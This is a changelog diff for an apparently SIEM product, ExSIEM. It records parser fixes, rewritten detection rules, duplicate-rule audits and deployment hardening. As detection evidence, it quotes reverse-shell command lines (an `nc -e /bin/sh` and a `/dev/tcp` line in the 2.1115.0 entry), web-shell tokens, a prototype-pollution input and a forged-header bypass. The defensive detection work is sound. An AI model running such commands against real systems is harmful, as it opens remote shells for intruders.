@@ -3,6 +3,3960 @@
 All notable changes to ExSIEM will be documented in this file.
 
 
+## [2.1116.0] - 2026-08-23
+
+### Fixed
+- **Six honeypot parsers no longer claim a block.** OpenCanary, T-Pot and Glastopf, JSON and syslog, all hardcoded `action: "deny"` — inverting the meaning of every decoy interaction. A decoy accepts and records; it enforces nothing, so it renders no verdict.
+- **OpenCanary syslog now reads `logdata`.** The account an attacker tried against the decoy was dropped by the syslog form while the JSON form read it. The supplied password is recorded as `credentialSupplied`, never stored — it is frequently a real credential sprayed from elsewhere.
+- **T-Pot's JSON message now carries `attacks`,** the count that decides its own level.
+- **Glastopf's syslog form now reads `response`,** the status the decoy returned.
+- **All six honeypots emit typed fields** — decoy service, sensor, attack class, HTTP status, source country, attack count — instead of message prose only.
+
+### Changed
+- The parser dead-code check "declines a JSON document AND parses JSON internally" now looks at *what* is decoded rather than *that* decoding occurs. Vendors embed JSON blobs in key=value syslog records routinely; the hazard is decoding the line already declined, and reintroducing `JSON.parse(line)` still fails the gate.
+
+## [2.1115.0] - 2026-08-23
+
+### One implant, the wrong framework's name on the alert
+
+A Havoc Demon check-in raised **"Cobalt Strike Beacon Indicator"**. The token was
+an unqualified `\bteamserver\b` — and teamserver is what every modern C2
+framework calls its controller. Havoc ships one. So do Sliver and Mythic.
+
+This is the defect invariant **844** exists to stop, one layer less obvious than
+the case that created it: that one was a Sliver *implant name* carried in the
+Metasploit rule, this one is a generic word for a component. The invariant
+covered two frameworks and now covers four — Cobalt Strike and Havoc added on
+evidence, not on anticipation.
+
+A mis-attributed alert is worse than a duplicate one. The responder goes looking
+for msfconsole sessions, or a Cobalt Strike teamserver, that do not exist.
+
+### Twelve criticals rewritten
+
+`nc -e /bin/sh` and `bash -i >& /dev/tcp/10.9.9.9/4444` — a reverse shell is a
+command line, and process telemetry records it verbatim. An Office binary as the
+**parent** of a script host, matched in both directions because vendors write the
+lineage either way round. `system:anonymous` reaching an actual resource. A
+Content-Security-Policy violation naming the host an injected checkout script
+tried to reach — the browser reports the skimmer, so the page does not have to.
+`MSOL_` and `AZUREADSSOACC`, the fixed-shape service accounts that *are* the
+hybrid-identity pivot. Purdue level numbers in a firewall permit, which is what
+an IT-to-OT crossing looks like in a log.
+
+### What the decoys found
+
+- **The Kubernetes rule needed an exclusion, not a tighter pattern.**
+  `system:anonymous` on `/healthz` is not an intrusion — it is every load
+  balancer and every readiness probe in the cluster, constantly, by design. The
+  finding is anonymous reaching a *resource*.
+- **The hybrid-identity rule fired on the scheduled sync.** A first draft paired
+  the account name with `sign-in`, `logon` and a bare `\bfrom\b` — and `MSOL_`
+  authenticates every thirty minutes for the rest of time, because that is its
+  job. Naming the account is not enough; the qualifier has to be something the
+  sync account has no reason to do, like resetting passwords or replicating
+  directory changes.
+- **A hash-mismatch branch needed to be order-independent.** The release pipeline
+  writes *"signed package … has unexpected hash"*, and a first draft required the
+  noun before the verb.
+
+### Five duplicates retired, found four different ways
+
+| pair | found by |
+| --- | --- |
+| POS Malware RAM Scraping ↔ Point-of-Sale RAM Scraping | name |
+| Multi-Cloud Privilege Escalation Chain ↔ Cross-Cloud Lateral Movement | name |
+| Industrial Network Purdue Model Violation ↔ IT-to-OT Network Lateral Movement | name |
+| Credit Card Data Skimming Detected ↔ E-Commerce Cart Data Skimming (Magecart) | **evidence audit**, 0.56 overlap / 0.75 containment |
+| Havoc C2 Framework Activity ↔ Havoc C2 Framework Demon Agent | only after the rewrite made one of them fire |
+
+The last row is worth keeping honest about: neither audit paired the Havoc rules
+beforehand. While both were prose chains there was nothing to pair — that is the
+blind spot recorded in the evidence tool's header, and it means the multiplicity
+bench is still doing work no static check replaces.
+
+### Gates
+
+**efficacy 784/784** (floor 636, was 763) · **false positives 0.00%** ·
+**multiplicity 1.48, worst case 4** with detected coverage 701 → 737 ·
+**reachability back to 100%** · no rule fires on the state it protects · no rule
+needs a verdict word on every branch · security regression **3,113** ·
+repo-integrity 14 · README claims 21 · tsc clean.
+
+PROVEN 548 → 562, UNTESTED 969 → 950, **critical UNTESTED 195 → 176**.
+Prose-chain ratchet 945 → 929.
+
+## [2.1114.0] - 2026-08-23
+
+### Fixed
+- **1Password Events API now parses.** Gated on `target_user` + `category`, its own pairing. A failed second factor renders at `error` with the account, the source address, the country and the session id as columns; a successful sign-in stays at `info`.
+- **LastPass Enterprise reporting API now parses.** `IP_Address` and `Username` in PascalCase-with-underscore are the gate. A shared-folder change renders at `warn` with the admin, the address and which secret moved. The free-text `Action` goes to `operation`, not to the verdict column.
+- **ExtraHop `mitre_tactics` no longer stringifies to `[object Object]`.** The Detections API returns objects (`{tactic_id, name, url}`); the tactic id is now read from them.
+- **ExtraHop participant addresses and event time.** `ipaddr` / `object_value` are read alongside the older webhook's `ip_addr`, and `start_time` is treated as milliseconds by magnitude instead of always multiplied by a thousand.
+- **ExtraHop no longer asserts a verdict.** It is an out-of-band NDR: it detects, and permits and denies nothing.
+
+### Changed
+- README, `docs/SUPPORTED_LOG_SOURCES.md` and `docs/DESIGN-PARTNERS.md` parser count 3,879 → 3,881.
+- **`tools/release-notes.mjs` now labels the banner it inserts.** It demoted the previous `Latest (…)` and wrote the new banner verbatim, so a banner spelled `> **X.Y.Z** — …` — the spelling the demotion itself produces — shipped a README with zero `Latest` labels and a red `parser-count-consistency`. 2.1113.0 shipped that way; the README banner is repaired.
+
+## [2.1113.0] - 2026-08-23
+
+### Security — the deployment edge (both Build 63 release blockers)
+
+- **EX63-001 — the public `/ai/*` proxy is removed.** `deploy/nginx.conf` rewrote it straight to `ai-service:8000`, a FastAPI service applying none of the application's trust boundary: no session, no API-key scope, no tenant authorization, no RBAC. Removed rather than merely authenticated because **nothing in the product calls it** — no route, client component or tool references `/ai/*` or `ai-service:8000`; ExSIEM's AI plane is `server/aiModelProvider.ts`, where model enablement, the per-user model and task ACLs, the budget and the inference log live. The unused `ai_service` upstream is gone too, so nothing can re-reference it.
+- **The service also authenticates itself now**, because "not routed publicly" is a property of one config file. `AI_SERVICE_TOKEN` is **required**: unset, the service answers `/health` and refuses everything else, failing closed rather than defaulting to open. Constant-time comparison. `AI_SERVICE_ALLOWED_MODELS` bounds what the operator's key can be spent on (`model` arrives in the request body; empty means nothing is callable). CORS is an allowlist — `allow_origins=["*"]` with `allow_credentials=True` is a contradiction the spec forbids and browsers reject, so it bought nothing while reading as deliberate. Request size is bounded before the body is held. Provider exception text is logged, not returned.
+- **EX63-002 — the production deployment terminates TLS exactly once.** `docs/UBUNTU_DEPLOYMENT.md` started the base stack (nginx with its TLS listener *and* HTTP→HTTPS redirect commented out) and then told the operator to install a second host nginx and copy the Docker-network config to `/etc/nginx/nginx.conf` — port collision, and upstreams (`exsiem`, `ai-service`) that resolve only inside the Compose network. Every production command now includes `-f deploy/docker-compose.tls.yml`; Step 5 documents choosing ONE reverse proxy; the certbot section leads with Caddy's automatic ACME and scopes the nginx-plugin path to the host-proxy alternative.
+- **The bundled HTTP proxy binds to loopback by default** (`EXSIEM_HTTP_BIND`, default `127.0.0.1`). Prose can be re-edited; a bind cannot be misunderstood. Base-alone is now a lab topology reachable from the host and nowhere else. The TLS overlay's `ports: !reset []` still releases those ports so Caddy owns 80/443.
+
+### Security — one definition of "may this address leave the building" (EX63-006)
+
+- **`server/ipScope.ts`.** `/api/enrich/ip/:ip` fetched `http://ip-api.com` and computed `isPrivate` from the response *afterwards*, so an RFC1918 address had already been disclosed by the time anything classified it — and the check was `10.|192.168.|172.16-31.|127.0.0.1`, missing loopback beyond `.1`, link-local (including the `169.254.169.254` cloud-metadata address), CGNAT, every reserved range and all of IPv6.
+- The audit found one instance; there were **nine implementations** in `server/`. Three were hardened and near-identical, each carrying a comment saying it "must match the hardened siblings" — three files kept in step by hand. The others had drifted: `routes.ts`'s log-geolocation used `startsWith("172.1")`, which also swallows 172.1.x.x and 172.10–172.15.x.x (public space, silently never geolocated); `aiContentDlp` was IPv4-only with no loopback or link-local, so a pasted `169.254.169.254` did not count toward the internal-network-plan DLP finding; `attackChainPredictor` and `security.ts` each missed CGNAT and the reserved ranges. A **ninth**, `uebaEngine.isPrivateOrLocalIp`, was found by the new gate rather than by the audit or by grepping the obvious names — impossible-travel depends on it, so `0.0.0.0` and the TEST-NET ranges counted as places to travel from.
+- `isPublicRoutableIp` is TRUE only for an address positively established as globally routable unicast: a wrong `true` discloses an internal address, a wrong `false` costs an enrichment. `tests/ip-scope-centralized.test.ts` fails the build on a tenth copy.
+
+### Security — a policy store that cannot be read has not decided to turn the policy off
+
+- **EX63-008 — `getSessionPolicy()` serves the last policy it actually read.** It returned `DEFAULT_SESSION_POLICY` on any error: idle timeout off, concurrent-session limit off, IP binding off. A tenant that had deliberately enabled all three lost all three during a partial policy-table failure, silently, at exactly the moment the store was misbehaving. A tenant this process has never read still gets the permissive default — there is nothing to keep enforcing — and both cases now log at error, once per outage.
+- **EX63-007 — the IP access gate keeps enforcing its last known rules.** It returned allow on any exception, which is right for the case it was written for (an IP-rules bug must never lock a tenant out) and wrong as an answer to "I could not read the policy" when the tenant has one. `readActiveIpRules()` distinguishes fresh / stale / never-known. Every availability guarantee survives: `/api/ip-access-rules` is still never gated so a locked-out admin can always delete the offending rule, `IP_ACCESS_RULES_ENFORCE=0` still disables enforcement entirely, and an unknown tenant still passes.
+- Both expose which tenants are being enforced from a stale read (`degradedSessionPolicyTenants()`, `degradedIpPolicyTenants()`). This is the third time this shape has been fixed here, after `aiAclState.ts` and `rbac.ts`: an unanswered authorization question is a third state, not a permissive one.
+
+### Correctness — the optional AI service
+
+- **EX63-003 — every analysis type has a contract the parser can honour.** `threat_detection` asked for strict JSON; `anomaly_detection` and the generic `else` asked for prose — and all three were fed to the same strict JSON parser, so following the anomaly prompt *correctly* produced `available=False` / `threat_level="unknown"`. The anomaly prompt now specifies the same schema, and an unsupported `analysis_type` is a **400** rather than a generic prompt whose answer will be discarded.
+- **EX63-004 — the cache key identifies the whole request.** It was `analysis:{tenant}:{hash(str(logs))}:{model}` — omitting `analysis_type`, so after a threat-detection result was cached an anomaly-detection request for the same logs returned the threat-detection summary without calling the analyzer, for up to the full hour. `hash()` on a str is also randomized per interpreter process, so the cache silently emptied on every restart. Now a canonical sorted-JSON document over tenant, analysis type, model, logs and a schema version, hashed with SHA-256. Only a result the parser validated is cached.
+- **EX63-005 — a cache is an optimisation, never a reason to hang.** The synchronous `redis` client was called from `async` handlers, so a slow or unreachable Redis blocked the event loop for every concurrent request including `/health`. Now `redis.asyncio` with a bounded timeout on every call. `from_url()` is lazy, so "Redis connection established" proved nothing and `/health` reported `cache_available` from object truthiness — a deliberately-broken Redis still read `healthy`. Liveness (`/health`, public, shallow) is now separate from readiness (`/ready`, authenticated, pings dependencies and reports `degraded`). Model metrics are keyed as a tuple: `rsplit("_", 1)` cut `gpt-3.5-turbo_threat_detection` into `gpt-3.5-turbo_threat` + `detection`. `uptime` returned the wall clock.
+
+### Durability — the ingest spool tells the truth about what it kept
+
+- **EX63-009 — partial serialization is no longer reported as whole-batch durability.** `append()` skipped events `JSON.stringify` could not represent and returned `appended: lines.length, dropped: 0`, so they were not merely lost but uncounted. `batchLogWriter.spill()` collapsed that to `true` whenever `appended > 0`, and its callers — `enqueue()`, `drainAllToSpool()` on the fatal-exception path — cleared their buffers. Measured on the shipped code: a 3-event batch `[ok, BigInt, ok]` returned `{appended: 2, dropped: 0}` and replayed IDs `[1, 3]`. `append()` now reports `unserializable`, and `spill()` returns true only when the whole batch reached the disk.
+- **`append()` also reports `consumed`, an INPUT prefix.** `appended` is not one — skipped events are removed before the write, so `buf.slice(appended)` (what `flushBufferToSpool` did) re-queues an event that *was* spooled while discarding the one that was not.
+- **EX63-010 — segments honour `segmentMaxBytes`.** `append()` serialized the whole array into one chunk, rolled once, then wrote it whole. Measured: `segmentMaxBytes=256` with ten ~90-byte events produced one **980-byte** segment. It now packs cap-aware runs, splitting at event boundaries; an event larger than the cap gets a segment of its own rather than being split (which would corrupt the NDJSON) or dropped (which is not a sanctioned loss). This matters twice: the disk bound is enforced by deleting *whole* segments, and replay `readFileSync()`s a segment entirely into memory.
+
+### Hardening — build provenance (EX63-011)
+
+- `docs/DEPLOYMENT.md` gains a build-provenance section, and `deploy/ai-service/requirements.txt` a header, documenting digest-pinning for container images, SHA-pinning for Actions, and `pip-compile --generate-hashes` + `--require-hashes` for the Python service — with the reason they are not defaults: digest pins without tooling to move them trade a supply-chain risk for a vulnerability-management one, so adopt them together with something that raises a PR when a digest moves. No malicious dependency or CVE was demonstrated.
+
+### Tests
+
+Five new gates, each verified red on reverting each defect, and wired into CI:
+`tests/ai-service-boundary.test.ts` (47), `tests/deployment-tls-topology.test.ts` (14), `tests/ip-scope-centralized.test.ts` (53), `tests/policy-store-outage-keeps-enforcing.test.ts` (25), `tests/ingest-spool-accounting.test.ts` (29).
+
+- `deploy/ai-service/test_main.py` (20 assertions) is the behavioural proof for the Python service, run against the real FastAPI app; the Node gate pins its structure, following the convention `tests/b41-audit-findings.test.ts` set for this service. Both were also run against a live `uvicorn` server: `/health` 200 unauthenticated, `/ready` `/models` `/metrics` `/analyze` all 401, a model outside the allowlist 400, an unknown `analysis_type` 400.
+- `passesIpAccessGate` is exported for the policy gate: whether a configured control still holds when its store cannot be read is exactly the kind of decision that must be asserted behaviourally, not by reading a catch block for its shape.
+
+## [2.1112.0] - 2026-08-22
+
+### Checking the neighbourhood first, and what it bought
+
+Every rewrite candidate in this batch was run past `rules:evidence` before it was
+touched — the discipline the previous release added after three rewrites turned
+out to duplicate rules that already existed. The result is measurable:
+
+| | 2.1104.0 | 2.1107.0 | 2.1109.0 | **2.1112.0** |
+| --- | --- | --- | --- | --- |
+| new co-firing pairs found after the fact | 1 | 3 | 0 | **0** |
+| multiplicity mean | 1.44 → 1.46 | 1.46 → 1.47 | 1.47 | **1.47 → 1.47** |
+
+This is the first batch where the mean did not move at all while coverage rose
+(701 → 716 detected). One candidate — a smart-contract rule in the previous
+release, and a reentrancy rule here — was dropped from the shortlist because the
+audit found its neighbour first.
+
+### The two audits are complementary, and now say so
+
+The evidence audit scored **"Turla Snake/Uroburos Rootkit"** and **"Turla Snake
+Rootkit Network Indicator"** at *zero*, while their names shout duplicate — and
+they are duplicates, carrying the same three malware names between them.
+
+The reason is worth recording in the tool: a prose chain's literals are English
+description words — "detect", "network", "group", "activity" — not evidence, and
+the noise list strips many of them, so two rules describing one technique in
+different prose barely intersect. **The evidence audit pairs bounded rules well
+and prose chains badly; the name audit is what finds those.** Neither replaces
+reading the pair. That limitation is now stated in the tool's own header.
+
+### Thirteen criticals rewritten
+
+The forged `Forwarded: for=[127.0.0.1]` header and the `Report Runner` user agent
+that are the Fortinet bypass. An Application-log 1000 naming `lsass.exe` and
+`wldap32.dll` — the victim of LDAPNightmare does not report a CVE, it reports
+that LSASS died. `google.iam.admin.v1.CreateServiceAccountKey`. Okta's
+`user.lifecycle.deactivate` — the *mass* in that rule's name comes from its
+threshold of five per admin, so the condition only ever had to match one event,
+and the old chain demanded the word "bulk" in a record describing a single user.
+An Oracle EBS concurrent program registered with execution method `Host`.
+`__proto__` in a request body, plain and URL-encoded.
+
+### What the decoys found
+
+- **Oracle EBS fired on every completed report.** A first draft's qualifier list
+  contained `program` — and an EBS instance finishes thousands of concurrent
+  requests a day, each logging that word. The qualifier has to name the dangerous
+  execution *method*.
+- **The PHI mail rule fired on a DLP scan that matched nothing.** DLP inspects
+  every outbound message and logs each scan, so `DLP` beside `patient` was enough
+  to raise a critical on a clean referral to a colleague. The **identical hole**
+  was then closed in the credit-card rule on the same evidence, with a decoy to
+  prove it, rather than waiting for it to be demonstrated a second time.
+- **A USB decoy was withdrawn as unfair.** "USB Mass Storage Device Connected"
+  fired on it and is not wrong to: reporting removable media is its entire
+  purpose, it says so in its name, and it is medium severity precisely because
+  the finding is *this happened*, not *this was an attack*. A decoy has to be
+  benign for every rule that sees it, and that one was only benign for the rule
+  it was aimed at.
+
+### A rule that asserted a breadth nobody had checked
+
+"Port Scan - Firewall Mass Deny From One Source" has conditions **identical** to
+"Port Scan - Single Source Hitting Many Destination Ports"; only the aggregation
+differs. That rule counts distinct ports, which is what defines a scan. This one
+counts denies and reaches fifteen from a single port being hammered — so a
+blocked brute force raised an alert titled *port scan*. Renamed to **"Firewall
+Deny Burst From One Source"**; the pattern and threshold are untouched.
+
+The evidence audit scored that pair 1.00. Nothing else would have found it:
+threshold rules are excluded from the multiplicity bench, because one event
+cannot fire them.
+
+### Gates
+
+**efficacy 763/763** (floor 636, was 748) · **false positives 0.00%** ·
+**multiplicity 1.47, worst case 4** with coverage 701 → 716 · every shipped rule
+reachable · no rule fires on the state it protects · no rule needs a verdict word
+on every branch · security regression **3,109** · repo-integrity 14 · README
+claims 21 · tsc clean.
+
+PROVEN 534 → 548, UNTESTED 986 → 969, **critical UNTESTED 208 → 195**.
+Prose-chain ratchet 961 → 945.
+
+## [2.1110.0] - 2026-08-23
+
+### Fixed
+
+- **A blocked request graded `debug`.** Forcepoint stamps CEF severity 0 on every web transaction, permitted and blocked alike, so a blocked download from a Malicious Web Sites category sat below info while `act=blocked` was one field over. This is the mirror of the Check Point note already in that file: there the action keyword alone under-alerted and reading the severity field was the fix; here the severity field alone under-alerts and reading the action is. The level is now the worst of the two, so a vendor that *does* grade its severity is never lowered.
+- **The same record said the opposite of what happened.** Forcepoint's CEF Name is the generic label "Transaction permitted", and the verdict never reached the message: `labelledVerdict` reads only the labelled `cs<N>Label`/`cs<N>` pairs, and CEF's own standard `act=` key was not in that chain. A message that states the opposite of the event is worse than a thin one.
+- **Vectra's Detect v2 shape was declined by both its parsers.** The detection object has no top-level `src_ip` — the source is nested under `src_host: { id, ip, name }`, with `dst_ips` an array beside it. A COMMAND & CONTROL detection at threat 88 / certainty 92 reached the generic JSON handler at `info` with neither endpoint. Its two scores are now columns, and `src_account` is read as the principal when Vectra attributes a detection to an account rather than a host.
+- **ProxySG's user was in the message, not the column.** The authenticated proxy user was printed into the text and never put in `user`, so a denied download of an executable could not be grouped or counted by the person who requested it — the field every threshold and UEBA rule keys on. ELFF's `-` for an unauthenticated request is already refused by `safeUser`.
+- **OneLogin's `event_type_name` was not in the action chain.** The API populates it on every record, and a record carrying it still fell through to the opaque `event_24` — a numbered action matches no rule and reads as nothing. Removing a user's MFA device is the step an account takeover takes before it uses the account, and it graded `info` because the level looked only for failure words. The admin who did it and the account it was done TO are different principals, and only the actor was named.
+
+### Gates
+
+- parser-universe block **3ck**, thirteen assertions. Each fix fails on revert and none crashes. The block pins what the changes must not cost: a CEF severity of 9 still outranks the new action floor, a permitted transaction at severity 0 is not raised, ELFF's `-` is still not a username, and an ordinary OneLogin login stays at `info`.
+- Ledger: **214 fixed, 2 open**.
+
+## [2.1109.0] - 2026-08-22
+
+### Finding duplicates before the work, not after
+
+Release 2.1107.0 rewrote twelve prose-chain rules on real vendor evidence. The
+multiplicity bench then reported that **three of the twelve** fired with an
+existing rule on 100% of the events they shared, and in every case the existing
+rule was bounded, correct, and better. The rewrites were redundant before they
+were written. Nothing caught it until a database, a full corpus run and a bench
+had all been paid for.
+
+The name-collision audit could not have found them either:
+
+| pair | shared name words | shared evidence |
+| --- | --- | --- |
+| Email Account Takeover - Rule Creation Post-Login ↔ Business Email Compromise Setup | none | `New-InboxRule`, `ForwardTo`, `DeleteMessage` |
+| Use-After-Free Memory Corruption Detected ↔ Use-After-Free Memory Exploitation | most | the same sanitizer label and NT status code |
+
+So there is now a second audit — `npm run rules:evidence` — that extracts the
+literal tokens each rule matches on and compares **those**. It scores set
+similarity *and* containment, because the shape that keeps turning up is a small
+prose-chain rule whose every token already appears in a bigger, better one, and
+similarity alone scores that pair low.
+
+Like the name audit, it reports **leads, not verdicts**, and is not a build gate:
+high overlap is often correct — "Server-Side Request Forgery" and "Cloud Instance
+Metadata Service (IMDS) Abuse" share `169.254.169.254` and always will, since one
+is the vector and the other the target. The multiplicity bench remains ground
+truth, because it measures rules *firing on real lines* rather than tokens
+resembling each other. What the audit buys is **order**.
+
+Invariant **853** pins it, and was shown to go red by unwiring the script.
+
+### Eight duplicates retired — four found by the new audit first
+
+Both members of these were dead prose chains, so each pair is now one rule and
+the survivor is rewritten on evidence: **backup credential access**, **Royal
+ransomware**, **SIM swapping**, and **smart-contract exploitation** — the last
+caught while it was still on the shortlist to rewrite separately.
+
+Four more duplicated a rule that was already correct: **SWIFT Financial Fraud**,
+**Ivanti Connect Secure Command Injection**, **OT/ICS Modbus Protocol Anomaly**,
+and **Persistence via Windows Accessibility Features**. Three of those duplicated
+rules rewritten in the last two releases — which is exactly how a prose chain
+hides: it never fires, so nothing ever reveals that something else covers it.
+
+### Eleven criticals rewritten on real evidence
+
+`Get-VBRCredentials` and the Veeam credentials table for backup credential theft.
+The `.royal` extension and the `-ep` flag that drives Royal's partial encryption.
+An ICCID change and a completed port-out for SIM swapping. `dropDatabase` beside
+a `READ_ME_TO_RECOVER` collection, plus `authorization=disabled` and
+`bindIp=0.0.0.0` — the misconfiguration that made the database reachable at all.
+`demon.x64.exe` and `KaynLdr` for Havoc. The credential prefixes `AKIA`, `ghp_`
+and `xoxb-`, which are fixed by the issuing provider and appear both in a
+scanner's finding and in a raw build log.
+
+**Ordinary English words are qualified throughout**, and the decoys test exactly
+that: `\bhavoc\b` against an incident note reading *"storm caused havoc with the
+branch links"*, `royal` against a payment from the Royal Bank of Scotland, and a
+sixteen-digit order reference against the card-number rule, which uses the issuer
+prefixes a PAN actually starts with.
+
+Two rules were also given the qualifier their name implied but their pattern
+lacked: the OSPF/EIGRP rule deliberately does **not** match the bare facility
+strings (`%OSPF-5-ADJCHG`), because a routed estate emits those all day.
+
+### Gates
+
+**efficacy 748/748** (floor 636, was 726) · **false positives 0.00%** across
+twelve new decoys · **multiplicity 1.47, worst case 4** with detected coverage
+679 → 701 · every shipped rule reachable · no rule fires on the state it protects
+· security regression **3,109** · repo-integrity 14 · README claims 21 · tsc clean.
+
+PROVEN 522 → 534, UNTESTED 1,006 → 986, **critical UNTESTED 228 → 208**.
+Prose-chain ratchet 980 → 961.
+
+## [2.1108.0] - 2026-08-23
+
+### Fixed
+
+- **KnowBe4's gate named none of the fields it sends.** `pst_id` is its Phishing Security Test identifier and `phish_prone_percentage` its own metric — nothing else emits either — while `campaign_id` is the spelling its API uses for what the list looked for as `campaign`. A real "Clicked Link" was declined and reached the generic JSON handler, stored with no campaign, no outcome and no principal; the target is nested under `user.email`, and reading `obj.user` as a string found an object.
+- **KnowBe4's `event_type` is the outcome, and was not read as one.** Only the separate `clicked_link` field was consulted, so the event that says the user took the bait graded `info`. "Data Entered" now outranks a click, because credentials were typed; merely opening the email stays `info`. Every message clause was also appended unconditionally, so a record stating none of them arrived as `campaign="" clicked= risk=0`.
+- **DocuSign's Connect webhook never names the vendor.** The parser's gate keyed on `docusign_audit_event` / `product: "docusign"` / `vendor: "docusign"`, and the dispatch pre-filter keyed on the `doc` 3-gram — so the parser could never have been reached however its own guard was widened; the two had to move together. A wire-authorization envelope completed by an external gmail address arrived as anonymous JSON. The SENDER is the principal in our directory; the signers are external parties, named in the message and in `fields.recipientAddress` rather than promoted to the user column.
+- **BeyondTrust PRA's message was the raw syslog line.** It writes the event under the bare key `event=` — `session_start`, `file_transfer` — and only the two `EventType` spellings were read, so with no event and no verdict the message fell through to the line itself. A contractor opening a shell session on a production database sat at `info` with `jump_item` (the system reached) and `jump_group` (the collection an access review is written against) both unread.
+
+### Gates
+
+- parser-universe block **3cj**, twelve assertions. Each fix fails on revert and none crashes. The block pins the banding it introduces: credentials typed outrank a click, and merely opening the email is still `info`.
+- Ledger: **209 fixed, 2 open**.
+
+## [2.1107.0] - 2026-08-22
+
+### Twelve more prose-chain criticals
+
+- **Cloud logging disabled** — CloudTrail records the API name, and only a handful
+  blind it: `StopLogging`, `DeleteTrail`, and `PutEventSelectors`, which quietly
+  narrows what a trail records while leaving it enabled.
+- **Heaven's Gate** — a far jump into code segment `0x33`, which switches a 32-bit
+  process into 64-bit mode so its syscalls miss the 32-bit hooks an EDR installed.
+- **TRITON / TRISIS / HatMan** — matched bare, because nothing else in a log is
+  called that. Everything else in the safety rule is qualified: `SIS` and `SIL`
+  appear in ordinary process engineering all day.
+- **SS7** — `SendRoutingInfoForSM`, `AnyTimeInterrogation`, `UpdateLocation`, each
+  qualified, because all of them are also how the network legitimately works.
+- **SWIFT** — MT103/MT202 by type, and `LAU` failures. The Bangladesh Bank theft
+  turned on suppressing the MT900/910 confirmations so nobody saw the money leave.
+- Plus **Kubernetes dashboard exposure**, **PLC logic downloads**, **Cl0p**,
+  **malicious install hooks**, and **use-after-free crashes**.
+
+### A quarter of the batch should never have been written
+
+The multiplicity bench named three of the twelve as firing with an existing rule
+on **100% of the events they shared**:
+
+| rewritten | already owned by | verdict |
+| --- | --- | --- |
+| Email Account Takeover - Rule Creation Post-Login | Business Email Compromise Setup | 8/8 events. The existing rule was already bounded and correct |
+| Kubernetes ClusterRoleBinding Privilege Escalation | Kubernetes RBAC Cluster Admin Binding Created | 4/4 events |
+| Use-After-Free Memory Corruption Detected | Use-After-Free Memory Exploitation | 4/4 events. It already read the sanitizer label, the NT status code and the bare technique name |
+
+All three retired into the survivors, carrying across only what they genuinely
+added. The lesson is a process one and it is recorded in `RETIRED_RULE_NAMES`
+where the next person will hit it: **check the technique's neighbourhood before
+rewriting, not after.** Two further overlaps were trimmed the same way — the
+MOVEit CVE numbers left the Cl0p rule (a dedicated MOVEit rule owns them, and
+carrying both put five alerts on one exploitation event) and `dependency
+confusion` left the npm rule.
+
+### "Terminated" is not only something that happens to employees
+
+`acme-worker.exe terminated with 0xC0000005 access violation` raised a **critical**
+alert about a former member of staff, on 100 of 100 samples. The rule paired the
+word "terminated" with a token list containing a bare `\baccess` — and processes,
+sessions, connections and recordings all terminate.
+
+The unambiguous stems (`offboarded`, `deprovisioned`, `leaver`) stay bare because
+nothing else in a log is called that. The two ambiguous ones now require an
+identity noun beside them — and `worker` is deliberately **not** in that list,
+because half the service processes in an estate are called something-worker.
+
+### A rule that claimed an authorisation check it never performed
+
+"PLC Configuration Change Detected" shipped at **critical**, titled *"Unauthorized
+PLC Configuration Change"*, and consulted no change record of any kind. A logic
+download and a run/program mode switch are ordinary maintenance; a plant does
+them on schedule. It is now **medium**, titled "PLC Logic or Mode Change
+Observed", and the finding is that the plant's logic changed — whether that was
+authorised is a question for a change record, not a claim this rule can make.
+
+### Two web-shell rules that shared their evidence
+
+Both carried `c99`, `b374k`, China Chopper and `?cmd=` — request-side tokens that
+"Web Shell Upload or Access Detected" already owns. The other is now narrowed to
+the shell's SOURCE (`eval` on request input, `shell_exec`, `passthru`), seen by a
+file-integrity monitor rather than by watching traffic, and renamed **"Web Shell
+Code Constructs in a Served File"** so the name says which of the two it is.
+
+### Gates
+
+**efficacy 726/726** (floor 636, was 702) · **false positives 0.00%** ·
+**multiplicity 1.46, worst case 4** with detected coverage 630 → 679 · every
+shipped rule reachable · no rule fires on the state it protects · security
+regression **3,104** · repo-integrity 14 · README claims 21 · tsc clean.
+
+PROVEN 512 → 522, UNTESTED 1,020 → 1,006, **critical UNTESTED 241 → 228**.
+Prose-chain ratchet 993 → 980.
+
+## [2.1106.0] - 2026-08-23
+
+### Fixed
+
+- **A Cato Networks block reported as ESET.** `threat_name` + `threat_type` is what every AV and SASE product calls the same pair, so the ESET gate read as "any JSON naming a threat and its type". A Cato anti-malware BLOCK was claimed by it and rendered `"Security Trojan.GenericKD on "` with an empty host, no user, no addresses and no verdict. Cato's own gate meanwhile keyed on `obj.cato` and `vendor: "cato"` — markers no deployment sends — so the record it should have taken was declined. Both halves are fixed, and Cato's parser now reads its own `action` and `user_name`, which it never did: even once claimed, a blocked Trojan graded `info` with no principal.
+- **ForeScout put an address in the hostname column.** CounterACT writes the endpoint's address under `Host=`, so an IP sat in `hostname` while `sourceIp` stayed empty and the message rendered a bare `ip=` beside it. `Action="Assign to VLAN"` was truncated at the space inside its own quotes — a verdict no vocabulary recognises — and reassigning a non-compliant endpoint to a remediation VLAN was not counted as enforcement. The RULE that matched was dropped entirely, so every match under one policy read identically.
+- **Terraform Cloud's audit trail reached no parser.** The gate expected a JSON:API `attributes` wrapper; the trail returns the documented element shape. A workspace flipped from remote to LOCAL execution — which moves every subsequent plan and apply, and the credentials they use, off the platform — arrived with no actor, no action and no resource.
+- **Illumio's gate required a SIEM-export-only field.** `pce_fqdn` does not appear on the auditable-events shape a webhook or poller receives, so a segmentation-POLICY change reached no Illumio parser: the rule set edited, who edited it and from where, all dropped. On that shape `action` is an OBJECT (the HTTP call) rather than a verdict, so it is not handed to a string field.
+- **Armis rendered question marks.** Every message clause was appended whether or not the record carried it, so an alert arrived saying `type=? category=?` — strings an analyst can search for, standing where a value would. It also read neither end of the connection it alerted on, so "communicating with an external IP" did not say with which.
+
+### Found by the gates, not by me
+
+- Tightening ESET moved a count across the vendor-attribution gate's threshold and exposed **two more** gates satisfiable entirely by keys twenty or more other parsers read: `parseAvastAVGJson` and `parseSplunkUbaJson`. My first attempt at the Avast gate was **wrong** — it widened rather than narrowed — and `parser-corpus` caught it immediately by routing a FireEye HX alert to Avast. Corrected to require Avast's own camelCase `threatName`.
+- The slot-gap ratchet then flagged four parsers leaving a canonical field empty. **Two were genuine** and are fixed: Okta's `actor` is a bare string on several webhook shapes, and Jamf's `computer` is a bare device name on its report exports. **Two were not**: SentinelOne's `accountName` is a tenant, and Juniper's `username` is already correctly refused when it reads `"N/A"` — filling either would fabricate a principal, which is the defect, not the fix. Net effect: the ratchet came down **13 → 11**.
